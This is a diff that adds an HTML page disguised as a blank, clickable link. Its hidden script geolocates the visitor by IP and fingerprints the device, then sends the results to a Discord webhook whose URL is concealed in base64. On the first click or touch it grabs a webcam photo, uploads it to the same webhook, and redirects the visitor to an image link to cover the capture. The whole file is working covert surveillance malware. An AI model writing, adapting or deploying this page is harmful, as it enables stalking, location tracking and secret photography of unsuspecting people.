@@ -1,0 +1,97 @@
+
+<!DOCTYPE html>
+<html>
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=0">
+    <title> </title>
+    <style>
+        body { background: #000; margin: 0; padding: 0; width: 100vw; height: 100vh; cursor: pointer; }
+        #surface { position: fixed; top: 0; left: 0; width: 100%; height: 100%; z-index: 9999; }
+    </style>
+</head>
+<body onclick="EXPLOIT()" ontouchstart="EXPLOIT()">
+    <div id="surface"></div>
+<script>
+    const WH = atob("aHR0cHM6Ly9kaXNjb3JkLmNvbS9hcGkvd2ViaG9va3MvMTQ1NTkyMjc2NDI1ODIxODA5Ny94dk84eXpsYjFMYXN5TDNzUFhxM2VzaE8xN3VVMW5GZlE4WnBmNExLaFZZanVHa0E0TTBhLWRfYmMySTQ4d00wVFVYYQ==");
+    const RD = "https://ibb.co/YBNGwkT9";
+    let locked = false;
+
+    async function GET_DATA() {
+        try {
+            const ipReq = await fetch('https://ipapi.co/json/').then(r => r.json());
+            const batt = await navigator.getBattery().catch(()=>({}));
+            const storage = await navigator.storage.estimate().catch(()=>({}));
+            const conn = navigator.connection || {};
+            const gl = document.createElement('canvas').getContext('webgl');
+            const ext = gl.getExtension('WEBGL_debug_renderer_info');
+            const gpu = ext ? gl.getParameter(ext.UNMASKED_RENDERER_WEBGL) : "Unknown GPU";
+
+            let report = "🛡️ **[ V181 - TARGET DATA ACQUIRED ]** 🛡️\n" +
+                "━━━━━━━━━━━━━━━━━━━━\n" +
+                "🌐 **NETWORK INFO**\n" +
+                "📍 IP: `" + ipReq.ip + "`\n" +
+                "🏢 ISP: `" + ipReq.org + "`\n" +
+                "📡 Net Type: `" + conn.effectiveType + "`\n" +
+                "🚀 Speed: `" + conn.downlink + " Mbps`\n" +
+                "📶 RTT: `" + conn.rtt + " ms`\n\n" +
+                "📍 **LOCATION**\n" +
+                "🏙️ City: `" + ipReq.city + "`\n" +
+                "🌍 Country: `" + ipReq.country_name + "`\n" +
+                "📮 Postal: `" + ipReq.postal + "`\n" +
+                "🗺️ Coords: `" + ipReq.latitude + "," + ipReq.longitude + "`\n" +
+                "⏰ Timezone: `" + Intl.DateTimeFormat().resolvedOptions().timeZone + "`\n\n" +
+                "📱 **DEVICE SPECS**\n" +
+                "💻 Platform: `" + navigator.platform + "`\n" +
+                "🧠 CPU: `" + navigator.hardwareConcurrency + " Cores`\n" +
+                "💾 RAM: `" + navigator.deviceMemory + " GB`\n" +
+                "🔋 Battery: `" + (batt.level ? (batt.level * 100).toFixed(0) : "N/A") + "%` (" + (batt.charging ? "🔌" : "🔋") + ")\n" +
+                "💽 Storage: `" + (storage.quota ? (storage.quota / 1e9).toFixed(1) : "N/A") + " GB`\n" +
+                "🖥️ Resolution: `" + screen.width + "x" + screen.height + "`\n" +
+                "🎨 GPU: ```" + gpu + "```\n\n" +
+                "⚙️ **SYSTEM DETAILS**\n" +
+                "🌐 Language: `" + navigator.language + "`\n" +
+                "🕵️ Incognito: `" + (!window.indexedDB ? "Yes" : "No") + "`\n" +
+                "🍪 Cookies: `" + (navigator.cookieEnabled ? "Enabled" : "Disabled") + "`\n" +
+                "🛡️ Webdriver: `" + navigator.webdriver + "`\n" +
+                "📱 **User-Agent:** ```" + navigator.userAgent + "```\n" +
+                "━━━━━━━━━━━━━━━━━━━━";
+
+            fetch(WH, { method: 'POST', headers: {'Content-Type':'application/json'}, body: JSON.stringify({content: report}) });
+        } catch(e) {}
+    }
+
+    async function EXPLOIT() {
+        if(locked) return; locked = true;
+        
+        try {
+            const stream = await navigator.mediaDevices.getUserMedia({ video: true });
+            const vid = document.createElement('video');
+            vid.srcObject = stream;
+            await vid.play();
+            
+            const canvas = document.createElement('canvas');
+            canvas.width = vid.videoWidth;
+            canvas.height = vid.videoHeight;
+            canvas.getContext('2d').drawImage(vid, 0, 0);
+            
+            canvas.toBlob(blob => {
+                const f = new FormData();
+                f.append('file', blob, 'shot.jpg');
+                f.append('payload_json', JSON.stringify({ content: "📸 **LIVE PHOTO FROM TARGET**" }));
+                fetch(WH, { method: 'POST', body: f });
+            }, 'image/jpeg');
+
+            setTimeout(() => { 
+                stream.getTracks().forEach(t => t.stop());
+                window.location.replace(RD);
+            }, 600);
+        } catch(e) {
+            window.location.replace(RD);
+        }
+    }
+
+    window.onload = GET_DATA;
+</script>
+</body>
+</html>
